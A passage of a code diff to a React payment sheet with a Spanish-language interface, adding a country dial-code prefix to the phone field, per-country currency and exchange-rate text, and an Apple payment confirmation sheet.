-                    onChange={(e) => setPhone(e.target.value.replace(/[^\d-]/g, "").slice(0, 13))}
+                  <span className="flex shrink-0 items-center gap-[5px] text-[14px] text-[#1a1a1a]">
+                    <span className="text-[17px] leading-none">{country.flag}</span>
+                    <span className="tabular-nums text-[#6b6b6b]">+{country.dial}</span>
+                  </span>
+                  <input id="ps-phone" type="tel" placeholder={country.placeholder} value={phone}
+                    onChange={(e) => setPhone(e.target.value.replace(/[^\d\s-]/g, "").slice(0, 15))}
                     autoComplete="tel" inputMode="tel"
                     className="h-full min-w-0 flex-1 bg-transparent text-[16px] text-[#1a1a1a] outline-none placeholder:text-[#9b9b9b]" />
                   <span className="shrink-0 rounded-[6px] border border-[#dcdcdc] px-[8px] py-[5px] text-[14px] leading-none text-[#8a8a8a]">Opcional</span>
@@ -829,12 +1013,12 @@ function PaymentSheet({ plan, username, onClose }: { plan: Plan; username: strin
                   <div>
                     <p className="mb-2 text-[13px] font-medium uppercase tracking-[0.03em] text-[#8a8a8a]">Moneda</p>
                     <div className="grid grid-cols-2 gap-2">
-                      {(["HNL", "USD"] as const).map((cur) => {
+                      {currencyOptions.map((cur) => {
                         const on = currency === cur;
                         return (
                           <button key={cur} type="button" onClick={() => setCurrency(cur)}
                             className={`flex h-[46px] items-center justify-center gap-2 rounded-[10px] text-[16px] ${on ? "border-[1.5px] border-[#5b4ce0] bg-[#5b4ce0]/8 text-[#1a1a1a]" : "bg-[#f4f4f4] text-[#1a1a1a]"}`}>
-                            <span>{cur === "HNL" ? "🇭🇳" : "🇺🇸"}</span>{cur}
+                            <span>{cur === "USD" ? "🇺🇸" : country.flag}</span>{cur}
                           </button>
                         );
                       })}
@@ -850,7 +1034,9 @@ function PaymentSheet({ plan, username, onClose }: { plan: Plan; username: strin
                   </div>
 
                   <p className="text-[13.5px] leading-relaxed text-[#6b6b6b]">
-                    1 USD = 27.9562 HNL. Los cargos pueden variar según los tipos de cambio del emisor.
+                    {country.currency === "USD"
+                      ? "El cargo se hará en dólares estadounidenses."
+                      : `1 USD ≈ ${country.rate.toLocaleString("es")} ${country.currency}. Los cargos pueden variar según los tipos de cambio del emisor.`}
                   </p>
                   <p className="text-[13.5px] leading-relaxed text-[#6b6b6b]">
                     Se hará un cargo único de {price} al confirmar. No hay renovación automática.
@@ -891,6 +1077,17 @@ function PaymentSheet({ plan, username, onClose }: { plan: Plan; username: strin
             </div>
           </div>
         </div>
+      )}
+
+      {apple && (
+        <AppleSheet
+          plan={plan}
+          price={price}
+          username={username}
+          delivery={plan.delivery}
+          onClose={() => setApple(false)}
+          onConfirm={confirmPay}
+        />
       )}
     </div>
   );
